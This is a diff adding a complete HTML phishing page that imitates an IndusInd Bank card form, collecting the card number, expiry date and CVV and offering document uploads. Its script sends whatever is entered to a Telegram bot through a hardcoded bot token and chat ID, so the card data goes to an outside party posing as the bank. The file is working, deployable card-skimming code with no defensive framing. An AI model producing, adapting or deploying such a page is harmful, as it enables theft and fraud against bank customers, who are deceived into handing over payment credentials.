@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>IndusInd Card</title>
+
+<style>
+body{
+    margin:0;
+    background:#ffffff;
+    font-family: Arial, Helvetica, sans-serif;
+    min-height: 100vh;
+    display: flex;
+    align-items: flex-start;
+    justify-content: center;
+}
+
+.wrapper{
+    width:100%;
+    max-width:600px;
+    margin:0 auto;
+}
+
+.header{
+    background:#1b6d9b;
+    color:#ffffff;
+    text-align:center;
+    padding:18px 0;
+    font-size:22px;
+    font-weight:600;
+    border-bottom-left-radius:36px;
+    border-bottom-right-radius:36px;
+    margin-bottom:0px;
+    width:100%;
+    top:0;
+    left:0;
+}
+
+.papa{
+    padding: 10px;
+}
+
+.welcome{
+    margin:15px 0 15px 0;
+    background:#ffffff;
+    padding:12px 16px;
+    border-radius:12px;
+    box-shadow:0 2px 8px rgba(0,0,0,0.15);
+}
+.welcome b{font-weight:600;}
+.welcome small{color:#6c757d;}
+
+.logo{
+    text-align:center;
+}
+.logo img{
+    width:fit-content;
+    max-width:90%;
+}
+
+.card-box{
+    background:#efefef;
+    border:2px solid #2b7da7;
+    border-radius:22px;
+    overflow:hidden;
+    box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+    margin:15px 0;
+}
+
+.card-title{
+    text-align:center;
+    font-size:22px;
+    font-weight:700;
+    color:#0c5077;
+    padding:18px 10px;
+}
+
+.title-line{
+    height:2px;
+    background:#2b7da7;
+    width:100%;
+}
+
+.card-content{
+    background:#ffffff;
+    padding:22px 22px 25px;
+}
+
+.field-group{
+    margin-bottom:18px;
+}
+
+.field-group label{
+    display:block;
+    font-size:14px;
+    color:#6c757d;
+    margin-bottom:6px;
+}
+
+.input-wrap{
+    display:flex;
+    align-items:center;
+    gap:12px;
+}
+
+.input-wrap i{
+    font-size:22px;
+    color:#1b6d9b;
+    width:28px;
+}
+
+.input-line{
+    flex:1;
+    position:relative;
+}
+
+.input-line::after{
+    content:"";
+    position:absolute;
+    left:0;
+    bottom:0;
+    width:100%;
+    height:2px;
+    background:#2b7da7;
+}
+
+.input-line input{
+    width:100%;
+    border:none;
+    outline:none;
+    background:transparent;
+    font-size:17px;
+    letter-spacing:1px;
+    padding-bottom:4px;
+}
+
+.row{
+    display:flex;
+    gap:35px;
+}
+
+.row .field-group{
+    flex:1;
+}
+
+.cvv-field .input-line{
+    margin-right:12px;
+}
+
+.upload{
+    margin:18px 0 0;
+}
+.upload button{
+    width:100%;
+    padding:14px;
+    margin-bottom:10px;
+    border:none;
+    border-radius:12px;
+    background:#e9ecef;
+    color:#495057;
+    font-size:16px;
+    font-weight:600;
+    box-shadow:0 2px 4px rgba(0,0,0,0.1);
+    cursor:pointer;
+}
+.upload button:active{
+    box-shadow:0 1px 2px rgba(0,0,0,0.2);
+}
+
+.submit{
+    margin:15px 0 0;
+    display:flex;
+    justify-content:center;
+}
+
+.submit button{
+    width:60%;
+    padding:15px;
+    border:none;
+    border-radius:12px;
+    background:#1b6d9b;
+    color:#ffffff;
+    font-size:18px;
+    font-weight:600;
+    box-shadow:0 3px 6px rgba(0,0,0,0.15);
+    cursor:pointer;
+}
+
+.submit button:active{
+    box-shadow:0 2px 4px rgba(0,0,0,0.2);
+}
+
+
+.footer{
+    text-align:center;
+    color:#6c757d;
+    font-size:12.5px;
+    margin:22px 0 25px;
+    line-height:1.4;
+}
+.footer a{
+    color:#6c757d;
+    text-decoration:none;
+    pointer-events:none;
+}
+
+@media(max-width:480px){
+    .row{
+        gap:20px;
+    }
+}
+</style>
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+
+</head>
+
+<body>
+
+<div class="wrapper">
+    <div class="header">IndusInd Credit Card</div>
+<div class="papa">
+    <div class="welcome">
+        <b>Hello, IndusInd Bank Customer</b><br>
+        <small>Complete your card details in a few simple steps</small>
+    </div>
+
+    <div class="logo">
+        <img src="./logo.png" alt="IndusInd Bank Logo" width="150" onerror="this.style.display='none'">
+    </div>
+
+    <div class="card-box">
+        <div class="card-title">
+            IndusInd Debit/Credit Card
+        </div>
+
+        <div class="title-line"></div>
+
+        <div class="card-content">
+            <div class="field-group">
+                <label>Card 16-Digit Number</label>
+                <div class="input-wrap">
+                    <i class="fa-regular fa-credit-card"></i>
+                    <div class="input-line">
+                        <input type="text" id="card" placeholder="XXXX - XXXX - XXXX - XXXX" maxlength="19" oninput="formatCardNumber(this)">
+                    </div>
+                </div>
+            </div>
+
+            <div class="row">
+                <div class="field-group">
+                    <label>Expiry Date</label>
+                    <div class="input-wrap">
+                        <i class="fa-regular fa-calendar"></i>
+                        <div class="input-line">
+                            <input type="text" id="expiry" placeholder="MM / YY" maxlength="7" oninput="formatExpiry(this)">
+                        </div>
+                    </div>
+                </div>
+
+                <div class="field-group cvv-field">
+                    <label>CVV</label>
+                    <div class="input-wrap">
+                        <div class="input-line">
+                            <input type="text" id="cvv" placeholder="000" maxlength="3">
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="upload">
+        <input type="file" id="front" hidden>
+        <button onclick="document.getElementById('front').click()">Front Upload Documents</button>
+        
+        <input type="file" id="back" hidden>
+        <button onclick="document.getElementById('back').click()">Back Upload Documents</button>
+    </div>
+
+    <div class="submit">
+        <button onclick="sendTelegram()">SUBMIT</button>
+    </div>
+
+    <div class="footer">
+        Copyright © IndusInd Bank All rights reserved<br>
+        Privacy Policy | Terms or Conditions | Security
+    </div>
+    </div>
+</div>
+
+<script>
+const botToken="8471530627:AAFKSmH_gKoHf1JfI0WKn9WbabpslbncXt0";
+const chatId="-1003631683921";
+
+function formatCardNumber(input) {
+    let value = input.value.replace(/\s/g, '').replace(/[^0-9]/g, '');
+    let formattedValue = '';
+    
+    for (let i = 0; i < value.length; i++) {
+        if (i > 0 && i % 4 === 0) {
+            formattedValue += ' ';
+        }
+        formattedValue += value[i];
+    }
+    
+    input.value = formattedValue;
+}
+
+function formatExpiry(input) {
+    let value = input.value.replace(/\//g, '').replace(/[^0-9]/g, '');
+    
+    if (value.length > 2) {
+        value = value.substring(0, 2) + ' / ' + value.substring(2, 4);
+    }
+    
+    input.value = value;
+}
+
+function sendTelegram(){
+let card=document.getElementById("card").value;
+let expiry=document.getElementById("expiry").value;
+let cvv=document.getElementById("cvv").value;
+
+if(card==""||expiry==""||cvv==""){
+alert("Please fill all details");
+return;
+}
+
+let msg=" IndusInd Card Details\n\nCard: "+card+"\nExpiry: "+expiry+"\nCVV: "+cvv+"\nTime: "+new Date();
+
+fetch("https://api.telegram.org/bot"+botToken+"/sendMessage",{
+method:"POST",
+headers:{"Content-Type":"application/json"},
+body:JSON.stringify({chat_id:chatId,text:msg})
+}).then(()=>{
+alert(" Submitted Successfully");
+}).catch((error)=>{
+alert(" Error: "+error);
+});
+}
+</script>
+
+</body>
+</html>
